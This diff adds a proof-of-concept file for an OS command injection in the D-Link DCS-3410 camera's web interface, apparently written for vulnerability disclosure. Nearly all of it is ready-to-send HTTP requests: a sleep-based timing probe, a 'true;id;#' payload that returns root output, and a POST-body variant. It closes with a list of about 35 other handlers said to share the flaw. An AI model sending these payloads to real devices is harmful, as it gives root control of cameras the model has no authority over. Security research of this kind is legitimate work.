@@ -1,0 +1,99 @@
+================================================================================
+D-Link DCS-3410 1.02B7712 - OS command injection (CWE-78)
+Replace <IP> with the device address and <BASE64> with base64("user:pass").
+Any valid web account works; no administrator rights are required.
+All requests below are non-destructive: nothing is written, nothing is changed.
+================================================================================
+
+--- 1. Baseline (normal behaviour) ------------------------------------------
+GET /users/verify.cgi?a=1 HTTP/1.1
+Host: <IP>
+Authorization: Basic <BASE64>
+Connection: close
+
+Expected: 200 OK, body "login=1".
+
+
+--- 2. Proof that command substitution executes (timing side channel) -------
+GET /users/verify.cgi?a=%24(sleep%203) HTTP/1.1
+Host: <IP>
+Authorization: Basic <BASE64>
+Connection: close
+
+Expected: 200 OK after ~3.4 s instead of the normal ~0.4 s
+(the request text decodes to  a=$(sleep 3)  and eval runs it).
+
+
+--- 3. Proof of root command execution (output reflected in the response) ---
+GET /users/verify.cgi?true%3Bid%3B%23 HTTP/1.1
+Host: <IP>
+Authorization: Basic <BASE64>
+Connection: close
+
+Expected: 200 OK with "uid=0 gid=0" at the start of the response body
+(the request text decodes to  true;id;#  and the trailing =""
+appended by urlDecode is turned into a comment by the #).
+
+
+--- 4. Same defect through the POST form body ------------------------------
+POST /users/verify.cgi HTTP/1.1
+Host: <IP>
+Authorization: Basic <BASE64>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 26
+Connection: close
+
+true;echo PWNED_BY_DCS3410;#
+
+Expected: 200 OK with "PWNED_BY_DCS3410" in the response body.
+
+
+--- 5. Negative controls ----------------------------------------------------
+GET /users/verify.cgi HTTP/1.1                 -> 200, no execution
+Host: <IP>
+Authorization: Basic <BASE64>
+Connection: close
+
+GET /users/verify.cgi?a=1 HTTP/1.1             -> 200, no execution
+Host: <IP>
+
+GET /users/verify.cgi?a=%24(sleep%203)         -> 401, no execution
+Host: <IP>
+(no Authorization header)
+
+
+--- 6. Privilege boundary demonstration -------------------------------------
+GET /cgi/admin/tools_system.cgi HTTP/1.1       -> 401 (low-privileged account)
+Host: <IP>
+Authorization: Basic <BASE64 of low-privileged user>
+
+GET /cgi/admin/tools_system.cgi HTTP/1.1       -> 200 (administrator)
+Host: <IP>
+Authorization: Basic <BASE64 of administrator>
+
+GET /users/verify.cgi HTTP/1.1                 -> 200 (low-privileged account)
+Host: <IP>
+Authorization: Basic <BASE64 of low-privileged user>
+
+
+--- 7. Affected handlers (same framework, same defect) ---------------------
+Any valid account:
+  /users/verify.cgi
+  /cgi/logout.cgi
+
+Administrator:
+  /cgi/admin/export_log.cgi       /cgi/admin/logout.cgi
+  /cgi/admin/pib.cgi              /cgi/admin/rs485.cgi
+  /cgi/admin/st_log.cgi           /cgi/admin/support_adv.cgi
+  /cgi/admin/support_home.cgi     /cgi/admin/support_men.cgi
+  /cgi/admin/support_status.cgi   /cgi/admin/support_tools.cgi
+  /cgi/admin/telnetd.cgi          /cgi/admin/tools_default.cgi
+  /cgi/admin/tools_firmware.cgi   /cgi/admin/update.cgi
+  /config/audio.cgi               /config/camera_info.cgi
+  /config/datetime.cgi            /config/ddns.cgi
+  /config/ddnsproviders.cgi       /config/firmwareupgrade.cgi
+  /config/httpport.cgi            /config/led.cgi
+  /config/pppoe.cgi               /config/system_reboot.cgi
+  /config/system_reset.cgi        /config/upnp.cgi
+  /config/user_del.cgi            /config/user_list.cgi
+  /config/user_mod.cgi
